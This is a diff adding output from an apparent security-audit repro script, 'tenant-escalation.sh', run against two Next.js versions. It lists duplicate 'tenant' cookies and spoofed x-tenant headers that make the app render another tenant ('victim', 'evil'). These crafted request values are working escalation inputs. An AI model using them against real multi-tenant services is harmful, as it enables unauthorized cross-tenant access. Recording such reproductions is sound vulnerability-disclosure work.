@@ -1,0 +1,16 @@
+# labesc
+Next.js 16.5.2
+$ ./audit/repro/tenant-escalation.sh 3210
+Cookie: tenant=acme                x-tenant: victim  -> <main>tenant.[acme].</main>
+Cookie: tenant=evil; tenant=acme   x-tenant: victim  -> <main>tenant.[victim].</main>
+Cookie: tenant=acme; tenant=evil   x-tenant: victim  -> <main>tenant.[evil].</main>
+Cookie: tenant=evil; tenant=acme   x-tenant: <none>  -> <main>tenant.[headers-from-client].</main>
+
+# labcanary
+Next.js 16.6.0-canary.21
+$ ./audit/repro/tenant-escalation.sh 3211
+Cookie: tenant=acme                x-tenant: victim  -> <main>tenant.[acme].</main>
+Cookie: tenant=evil; tenant=acme   x-tenant: victim  -> <main>tenant.[victim].</main>
+Cookie: tenant=acme; tenant=evil   x-tenant: victim  -> <main>tenant.[evil].</main>
+Cookie: tenant=evil; tenant=acme   x-tenant: <none>  -> <main>tenant.[headers-from-client].</main>
+
